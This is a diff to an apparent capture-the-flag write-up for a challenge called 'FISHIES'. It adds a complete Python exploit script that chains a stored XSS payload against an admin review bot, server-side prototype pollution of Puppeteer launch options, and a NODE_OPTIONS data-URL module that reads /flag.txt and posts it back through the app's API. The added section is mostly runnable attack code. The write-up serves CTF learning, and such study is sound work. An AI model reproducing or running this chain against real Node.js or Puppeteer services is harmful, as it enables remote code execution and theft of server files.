@@ -56,20 +56,7 @@ It does not reject `__proto__`. I used a JSON body containing that key to make `
 
 The review handler launches Puppeteer with fixed Chrome arguments. However, Puppeteer also reads launch options such as `executablePath` and `env`. Those missing own properties can be resolved through the polluted `Object.prototype`.
 
-I set the inherited launch options to:
-
-```json
-{
-  "__proto__": {
-    "executablePath": "/usr/local/bin/npm",
-    "env": {
-      "PATH": "/usr/local/bin:/usr/bin:/bin",
-      "HOME": "/tmp",
-      "NODE_OPTIONS": "--import=data:text/javascript,..."
-    }
-  }
-}
-```
+I set the inherited `executablePath` to `/usr/local/bin/npm` and `env` to a dictionary containing `PATH`, `HOME`, and `NODE_OPTIONS`. The latter carries a fully percent-encoded `--import=data:text/javascript,` URL. The **Complete exploit** section below builds the exact value programmatically rather than using an abbreviated placeholder.
 
 I first tried `node` as the executable, but that failed: Node treated Chrome's launch arguments as invalid Node options. The npm launcher runs a Node script first, then passes along its arguments. Node processes `NODE_OPTIONS` before that script, so the `--import` data URL executes before npm handles the Chrome arguments.
 
@@ -90,6 +77,127 @@ await fetch('http://127.0.0.1:80/api/fish', {
 ```
 
 Two reviews were necessary. I reported the XSS fish first to pollute the server-side prototype. I then triggered another review so the next Puppeteer launch would inherit `executablePath` and `env`. The npm process loaded my module through `NODE_OPTIONS`, and the flag appeared in a new fish entry.
+
+### Complete exploit
+
+The following integrated Python script reconstructs the exploit from the retained payload components. It is not a verbatim copy of the original terminal session. It constructs the complete JavaScript preload module and `NODE_OPTIONS` value at runtime, with no abbreviated payloads. The script requires `requests` (`python3 -m pip install requests`). Set the `FISHIES_URL` environment variable to an authorized challenge instance URL before running it. The optional `FISHIES_SECOND_FISH_ID` variable selects an existing fish for the second review (default: `1`).
+
+```bash
+python3 - <<'PY'
+import html
+import json
+import os
+import re
+import time
+from urllib.parse import quote
+
+import requests
+
+BASE = os.environ.get('FISHIES_URL', '').rstrip('/')
+if not BASE.startswith(('http://', 'https://')):
+    raise SystemExit('Set FISHIES_URL to the authorized challenge instance URL')
+second_fish_id = os.environ.get('FISHIES_SECOND_FISH_ID', '1')
+if not second_fish_id.isdecimal():
+    raise SystemExit('FISHIES_SECOND_FISH_ID must be a numeric fish ID')
+s = requests.Session()
+s.trust_env = False
+
+# Complete preload module: reads the flag and posts it back as a fish.
+module = """import fs from 'node:fs';
+const value = fs.readFileSync('/flag.txt', 'utf8').trim();
+await fetch('http://127.0.0.1:80/api/fish', {
+  method: 'POST',
+  headers: {'Content-Type': 'application/json'},
+  body: JSON.stringify({ascii: 'FLAG:' + value, fishData: {}})
+});
+"""
+node_options = '--import=data:text/javascript,' + quote(module, safe='')
+
+# Keep __proto__ as a literal own property in the serialized JSON.
+pollution = json.dumps({
+    '__proto__': {
+        'executablePath': '/usr/local/bin/npm',
+        'env': {
+            'PATH': '/usr/local/bin:/usr/bin:/bin',
+            'HOME': '/tmp',
+            'NODE_OPTIONS': node_options,
+        },
+    },
+    'hue': 731,
+}, separators=(',', ':'))
+
+# Script-element JavaScript avoids arrows (>) corrupted by escape().
+js = (
+    "fetch('/api/admin/fish/'+location.hash.slice(5)"
+    "+'/fishData',{method:'PATCH',"
+    "headers:{'Content-Type':'application/json'},"
+    'body:' + json.dumps(pollution) + '})'
+)
+
+payload = (
+    '<</pre x=<><</section x=<><</template x=<><<script x=<>'
+    + js
+    + '</script x=<'
+)
+
+def fish_hue(page, fish_id):
+    anchor = re.search(
+        r'<a\b(?=[^>]*href="#fish' + str(fish_id) + r'")[^>]*>', page
+    )
+    if anchor:
+        match = re.search(r'--hue:(\d+)', anchor.group())
+        if match:
+            return int(match.group(1))
+    return None
+
+print('=== f0rk(3); | FISHIES | COMPLETE EXPLOIT ===', flush=True)
+print('[TARGET]', BASE, flush=True)
+print('[NODE_OPTIONS BYTES]', len(node_options), flush=True)
+print('[XSS PAYLOAD BYTES]', len(payload), flush=True)
+
+r = s.post(BASE + '/api/fish', json={
+    'ascii': payload, 'fishData': {'hue': 190},
+}, timeout=15)
+r.raise_for_status()
+fish_id = r.json()['id']
+print('[FISH]', fish_id, flush=True)
+
+r = s.post(BASE + f'/api/fish/{fish_id}/report', timeout=15)
+print('[FIRST REPORT]', r.status_code, r.text[:150], flush=True)
+r.raise_for_status()
+
+for _ in range(30):
+    time.sleep(1)
+    page = s.get(BASE + '/', timeout=12).text
+    if fish_hue(page, fish_id) == 731:
+        print('[GO] ADMIN PATCH CONFIRMED', flush=True)
+        break
+else:
+    raise SystemExit('[HOLD] Admin PATCH not confirmed; second review skipped')
+
+# A fresh Puppeteer launch now consumes the inherited properties.
+r = s.post(BASE + f'/api/fish/{second_fish_id}/report', timeout=15)
+print('[SECOND REPORT]', r.status_code, r.text[:150], flush=True)
+r.raise_for_status()
+
+for _ in range(45):
+    time.sleep(2)
+    page = s.get(BASE + '/', timeout=12).text
+    texts = re.findall(
+        r'<pre class="fish-detail__ascii">(.*?)</pre>', page, re.S
+    )
+    for raw in texts:
+        value = html.unescape(raw).strip()
+        match = re.search(r'FLAG:(PP\{[^}\r\n]+\})', value)
+        if match:
+            print('[SOLVED] FLAG:', match.group(1), flush=True)
+            raise SystemExit(0)
+
+print('[HOLD] Flag fish not found; inspect review logs')
+PY
+```
+
+The first reported fish delivers the XSS and pollutes the Node.js prototype. The next review triggers a new Puppeteer launch, causing the inherited options to run npm and load the flag-reading module. The hue change is a check that the administrator's PATCH took effect; the new `FLAG:` fish is the result of the second stage. The script assumes that the second fish ID exists and that the original application endpoints are still available.
 
 ### Flag
 
